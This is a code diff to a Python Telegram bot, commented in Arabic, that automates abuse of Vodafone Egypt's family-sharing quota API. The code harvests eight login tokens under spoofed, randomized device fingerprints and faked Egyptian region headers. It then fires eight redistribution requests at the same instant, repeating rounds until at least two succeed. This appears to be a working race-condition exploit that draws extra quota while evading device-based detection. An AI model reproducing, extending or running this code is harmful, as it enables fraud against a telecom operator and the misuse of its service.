@@ -2,18 +2,27 @@ import os
 import asyncio
 import json
 import random
+import socket
+import string
 import threading
 import time
 from collections import deque
 
 import requests
 from requests.adapters import HTTPAdapter
+import urllib3.util.connection as urllib3_cn
 from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
 from telegram.constants import ParseMode
 from telegram.ext import (
     Application, CommandHandler, ConversationHandler, MessageHandler,
     CallbackQueryHandler, ContextTypes, filters
 )
+
+# ==================== إجبار IPv4 ====================
+def _force_ipv4():
+    urllib3_cn.allowed_gai_family = lambda: socket.AF_INET
+
+_force_ipv4()
 
 # ==================== الإعدادات ====================
 BOT_TOKEN = os.getenv("BOT_TOKEN")
@@ -30,22 +39,38 @@ if not ADMIN_IDS:
 
 print(f"✅ تم تحميل الإعدادات. الآيدي: {ADMIN_IDS}")
 
-WAIT_HALF_MINUTE = 30
-TOKENS_TARGET = 8          # عدد التوكنات المطلوبة
-PRE_LAUNCH_WAIT = 5        # العد التنازلي قبل الضربة
-REFRESH_EVERY_ROUNDS = 3   # تجديد التوكنات بعد كل 3 محاولات/جولات
+WAIT_HALF_MINUTE = 15       # الانتظار بين الجولات عند عدم الوصول للهدف
+TOKENS_TARGET = 8           # عدد التوكنات المطلوبة
+NEED_SUCCESS = 2            # الحد الأدنى للنجاح المطلوب في الجولة
+PRE_LAUNCH_WAIT = 5         # العد التنازلي قبل الضربة
+REFRESH_EVERY_ROUNDS = 3    # تجديد التوكنات كل 3 محاولات
 
-# ==================== بصمات الـ 8 أجهزة المختلفة ====================
-DEVICE_PROFILES = [
-    {"device_id": "f697c5a6fddf1ba7", "ua": "okhttp/4.12.0", "x-dev": "Xiaomi 25098RA98G", "ver": "2026.8.1.1", "build": "1198", "os": "16"},
-    {"device_id": "7542adb4386b7f88", "ua": "okhttp/4.11.0", "x-dev": "Samsung SM-A165F", "ver": "2025.11.1", "build": "1063", "os": "16"},
-    {"device_id": "2ce52ca749270036", "ua": "okhttp/4.10.0", "x-dev": "Xiaomi Redmi Note 7S", "ver": "2026.4.1", "build": "1139", "os": "10"},
-    {"device_id": "a37fcec963ac36ba", "ua": "okhttp/4.9.3", "x-dev": "INFINIX Infinix X6870", "ver": "2025.10.3", "build": "1050", "os": "16"},
-    {"device_id": "1a2b3c4d5e6f7g8h", "ua": "okhttp/4.8.1", "x-dev": "Huawei P30 Lite", "ver": "2026.2.5", "build": "1105", "os": "12"},
-    {"device_id": "9i8h7g6f5e4d3c2b", "ua": "okhttp/4.7.2", "x-dev": "Oppo A15", "ver": "2026.1.0", "build": "1090", "os": "11"},
-    {"device_id": "5e4d3c2b1a0f9e8d", "ua": "okhttp/4.12.0", "x-dev": "Realme C25", "ver": "2026.0.9", "build": "1080", "os": "10"},
-    {"device_id": "a1b2c3d4e5f6a7b8", "ua": "okhttp/4.11.0", "x-dev": "Tecno Spark 8", "ver": "2025.9.5", "build": "1070", "os": "10"}
+# ==================== بصمات أجهزة مصرية ====================
+EGYPT_DEVICE_PROFILES = [
+    {"ua": "okhttp/4.12.0", "x-dev": "Xiaomi 25098RA98G", "ver": "2026.8.1.1", "build": "1198", "os": "16"},
+    {"ua": "okhttp/4.11.0", "x-dev": "Samsung SM-A165F", "ver": "2025.11.1", "build": "1063", "os": "16"},
+    {"ua": "okhttp/4.10.0", "x-dev": "Xiaomi Redmi Note 13", "ver": "2026.7.2", "build": "1182", "os": "15"},
+    {"ua": "okhttp/4.11.0", "x-dev": "Samsung SM-A546E", "ver": "2026.6.4", "build": "1168", "os": "15"},
+    {"ua": "okhttp/4.10.0", "x-dev": "Oppo CPH2557", "ver": "2026.5.1", "build": "1150", "os": "14"},
+    {"ua": "okhttp/4.9.3", "x-dev": "Realme RMX3834", "ver": "2026.4.3", "build": "1141", "os": "14"},
+    {"ua": "okhttp/4.12.0", "x-dev": "Samsung SM-A155F", "ver": "2026.3.8", "build": "1120", "os": "14"},
+    {"ua": "okhttp/4.11.0", "x-dev": "Samsung SM-A245F", "ver": "2026.1.2", "build": "1092", "os": "13"},
 ]
+
+def _random_hex(length: int = 16) -> str:
+    return "".join(random.choices("0123456789abcdef", k=length))
+
+def _random_digital_id(length: int = 13) -> str:
+    chars = string.ascii_uppercase + string.digits
+    return "".join(random.choices(chars, k=length))
+
+def build_device_profile(idx: int, cycle_offset: int = 0) -> dict:
+    base = EGYPT_DEVICE_PROFILES[(cycle_offset + idx) % len(EGYPT_DEVICE_PROFILES)]
+    return {
+        **base,
+        "device_id": _random_hex(16),
+        "digitalId": _random_digital_id(13),
+    }
 
 # ==================== الصلاحيات ====================
 ALLOWED_USERS = list(ADMIN_IDS)
@@ -199,13 +224,19 @@ def login_with_profile(msisdn, password, profile):
     headers = {
         'User-Agent': profile["ua"],
         'Accept': "application/json, text/plain, */*",
+        'Accept-Encoding': "gzip",
         'silentLogin': "true",
         'clientId': "AnaVodafoneAndroid",
-        'Accept-Language': "ar",
+        'Accept-Language': "ar-EG",
+        'x-agent-region': "EG",
+        'x-agent-country': "EG",
+        'x-agent-operatingsystem': profile["os"],
         'x-agent-device': profile["x-dev"],
         'x-agent-version': profile["ver"],
         'x-agent-build': profile["build"],
-        'device-id': profile["device_id"]
+        'device-id': profile["device_id"],
+        'digitalId': profile["digitalId"],
+        'msisdn': msisdn,
     }
     payload = {
         'grant_type': 'password',
@@ -225,7 +256,7 @@ def login_with_profile(msisdn, password, profile):
     finally:
         sess.close()
 
-def get_8_tokens(owner, password, log=print, stop_event=None):
+def get_8_tokens(owner, password, log=print, stop_event=None, cycle_offset=0):
     tokens = []
     attempt_idx = 0
     consecutive_failures = 0
@@ -234,7 +265,7 @@ def get_8_tokens(owner, password, log=print, stop_event=None):
         if stop_event and stop_event.is_set():
             break
 
-        profile = DEVICE_PROFILES[attempt_idx % len(DEVICE_PROFILES)]
+        profile = build_device_profile(attempt_idx, cycle_offset=cycle_offset)
         attempt_idx += 1
         needed = len(tokens) + 1
 
@@ -263,17 +294,6 @@ def get_8_tokens(owner, password, log=print, stop_event=None):
 
     return tokens
 
-def refresh_tokens_loop(owner, password, view: LiveView, log=print, stop_event=None):
-    view.set_status(f"🔄 جاري تجديد الـ {TOKENS_TARGET} توكنات...")
-    log(f"🔄 بدء تجديد التوكنات بعد إتمام {REFRESH_EVERY_ROUNDS} محاولات...")
-    new_tokens = get_8_tokens(owner, password, log=log, stop_event=stop_event)
-    if stop_event and stop_event.is_set():
-        return None
-    if len(new_tokens) >= TOKENS_TARGET:
-        log("✅ تم تجديد جميع التوكنات بنجاح!")
-        return new_tokens
-    return None
-
 # ==================== PAYLOADS & HEADERS ====================
 def build_redistribute_payload(owner, member, mi, voice, sms):
     return {
@@ -301,14 +321,18 @@ def build_headers(source_type, token_info, owner):
             'User-Agent': profile["ua"],
             'Connection': "Keep-Alive",
             'Accept': "application/json",
+            'Accept-Encoding': "gzip",
             'api-version': "v2",
             'device-id': profile["device_id"],
+            'digitalId': profile["digitalId"],
             'x-agent-operatingsystem': profile["os"],
             'clientId': "AnaVodafoneAndroid",
             'x-agent-device': profile["x-dev"],
             'x-agent-version': profile["ver"],
             'x-agent-build': profile["build"],
-            'Accept-Language': "ar",
+            'Accept-Language': "ar-EG",
+            'x-agent-region': "EG",
+            'x-agent-country': "EG",
             'Content-Type': "application/json; charset=UTF-8",
             'Authorization': f'Bearer {token}',
             'msisdn': owner
@@ -317,24 +341,24 @@ def build_headers(source_type, token_info, owner):
     else:
         h = {
             'Accept': 'application/json',
-            'Accept-Language': 'AR',
+            'Accept-Language': 'ar-EG,ar;q=0.9',
             'Content-Type': 'application/json',
             'Origin': 'https://web.vodafone.com.eg',
             'Referer': 'https://web.vodafone.com.eg/spa/familySharing',
-            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)',
+            'User-Agent': 'Mozilla/5.0 (Linux; Android 15; SM-A165F) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Mobile Safari/537.36',
             'clientId': 'WebsiteConsumer',
             'api-version': 'v2',
             'Authorization': f'Bearer {token}',
             'msisdn': owner
         }
-        cookies = {'GUEST_LANGUAGE_ID': 'ar_SA', 'firstLogin': 'true', 'msisdn': owner}
-        return h, WEB_CG_URL, cookies, "🌐 ويب"
+        cookies = {'GUEST_LANGUAGE_ID': 'ar_EG', 'firstLogin': 'true', 'msisdn': owner, 'countryCode': 'EG'}
+        return h, WEB_CG_URL, cookies, "🌐 ويب (مصر)"
 
 # ==================== THE 8-SHOT BURST ROUND ====================
 def launch_8_requests(owner, members, quota_data, tokens, stop_event, log):
     if len(tokens) < TOKENS_TARGET:
         log("⚠️ مفيش 8 توكنات جاهزة!")
-        return
+        return 0
 
     log("🛠️ جاري تجهيز الـ 8 طلبات (4 ويب + 4 أبلكيشن)...")
     prepared_items = []
@@ -343,7 +367,7 @@ def launch_8_requests(owner, members, quota_data, tokens, stop_event, log):
         if stop_event and stop_event.is_set():
             for item in prepared_items:
                 item[5].close()
-            return
+            return 0
         src = 'mobile' if i % 2 == 0 else 'web'
         tok_info = tokens[i]
         member = members[i % len(members)]
@@ -363,12 +387,12 @@ def launch_8_requests(owner, members, quota_data, tokens, stop_event, log):
         if stop_event and stop_event.is_set():
             for item in prepared_items:
                 item[5].close()
-            return
+            return 0
         log(f"⏱️ {sec}...")
         if not interruptible_sleep(1.0, stop_event, step=0.1):
             for item in prepared_items:
                 item[5].close()
-            return
+            return 0
 
     log("🚀 إطلاق الـ 8 طلبات الآن في نفس اللحظة!")
 
@@ -414,47 +438,63 @@ def launch_8_requests(owner, members, quota_data, tokens, stop_event, log):
         log(f"{mark} {r['platform']} -> {r['member']}{code_txt}")
 
     log(f"📊 نتيجة الضربة: نجح {len(successes)} من {TOKENS_TARGET} طلبات.")
+    return len(successes)
 
 # ==================== ENGINE ====================
 def run_engine(owner, password, members, quota_data, view: LiveView, stop_event):
     def log(m):
         view.log(m)
 
+    refresh_cycle = 0
     view.set_status(f"⏳ جاري تجميع {TOKENS_TARGET} توكنات...")
     log(f"🔑 بدء تجميع {TOKENS_TARGET} توكنات (مستمر حتى الاكتمال أو الإيقاف)...")
-    tokens = get_8_tokens(owner, password, log=log, stop_event=stop_event)
+    tokens = get_8_tokens(owner, password, log=log, stop_event=stop_event, cycle_offset=0)
 
-    if stop_event.is_set() and len(tokens) < TOKENS_TARGET:
-        view.set_status("🛑 *تم الإيقاف قبل اكتمال التوكنات*")
+    if stop_event.is_set():
+        view.set_status("🛑 *تم الإيقاف*")
         view.finalize('stopped')
         return
 
     log(f"✅ اكتملت الـ {TOKENS_TARGET} توكنات بنجاح!")
 
     round_no = 0
+    rounds_with_current_tokens = 0
+
     while not stop_event.is_set():
+        if rounds_with_current_tokens >= REFRESH_EVERY_ROUNDS:
+            refresh_cycle += 1
+            log(f"🔄 مضت {REFRESH_EVERY_ROUNDS} محاولات — جاري تجديد الـ {TOKENS_TARGET} توكنات...")
+            new_tokens = get_8_tokens(
+                owner, password, log=log, stop_event=stop_event,
+                cycle_offset=refresh_cycle * TOKENS_TARGET
+            )
+            if stop_event.is_set():
+                view.set_status("🛑 *تم الإيقاف*")
+                view.finalize('stopped')
+                return
+            if len(new_tokens) >= TOKENS_TARGET:
+                tokens = new_tokens
+                rounds_with_current_tokens = 0
+                log("✅ تم تجديد جميع التوكنات بنجاح!")
+
         round_no += 1
-        view.set_status(f"🚀 الجولة #{round_no} قيد التنفيذ")
+        rounds_with_current_tokens += 1
+        view.set_status(f"🚀 الجولة #{round_no} قيد التنفيذ (الهدف: {NEED_SUCCESS} نجاح)")
         log(f"▶️ بدء الجولة #{round_no}")
 
-        launch_8_requests(owner, members, quota_data, tokens, stop_event, log)
+        success_count = launch_8_requests(owner, members, quota_data, tokens, stop_event, log)
 
         if stop_event.is_set():
             break
 
-        # بعد كل 3 محاولات/جولات يتم تجديد التوكنات
-        if round_no % REFRESH_EVERY_ROUNDS == 0:
-            refreshed = refresh_tokens_loop(owner, password, view, log=log, stop_event=stop_event)
-            if stop_event.is_set():
-                break
-            if refreshed and len(refreshed) >= TOKENS_TARGET:
-                tokens = refreshed
+        if success_count >= NEED_SUCCESS:
+            log(f"🎯 تحقق المطلوب: نجح {success_count}/{TOKENS_TARGET} (المطلوب {NEED_SUCCESS} فأكثر).")
+            view.set_status(f"✅ *تم تحقيق الهدف ({success_count}/{TOKENS_TARGET}) في الجولة #{round_no}*")
+            view.finalize('done')
+            return
 
-        if stop_event.is_set():
-            break
-
+        log(f"⚠️ نجح {success_count} فقط (الأقل المطلوب {NEED_SUCCESS}) — انتظار {WAIT_HALF_MINUTE} ثانية للمحاولة التالية...")
         view.set_status(f"⏳ انتظار {WAIT_HALF_MINUTE} ثانية قبل الجولة #{round_no + 1}")
-        log(f"⏳ انتظار {WAIT_HALF_MINUTE} ثانية قبل الجولة التالية...")
         if not interruptible_sleep(WAIT_HALF_MINUTE, stop_event):
             break
 
@@ -466,7 +506,7 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not can_use(update.effective_user.id):
         await update.message.reply_text(f"❌ مش مسموحلك.\nID: {update.effective_user.id}")
         return
-    await update.message.reply_text("أهلاً 👋\n• /run — بدء تقسيم الكوتا (8 طلبات)")
+    await update.message.reply_text("أهلاً 👋\n• /run — بدء تقسيم الكوتا (هدف ≥ 2 نجاح)")
 
 async def run_cmd(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not can_use(update.effective_user.id):
@@ -519,7 +559,8 @@ async def got_quota(update: Update, context: ContextTypes.DEFAULT_TYPE):
     view.set_header(
         f"👤 الأونر: `{data['owner']}`\n"
         f"👥 الأعضاء: `{len(data['members'])}`\n"
-        f"📦 الكوتا: {text[0]}م | {text[1]}د | {text[2]}ر"
+        f"📦 الكوتا: {text[0]}م | {text[1]}د | {text[2]}ر\n"
+        f"🎯 شرط التوقف للنجاح: ≥ {NEED_SUCCESS} طلبات"
     )
     view.set_status("⏳ جاري التنفيذ...")
     view.start()
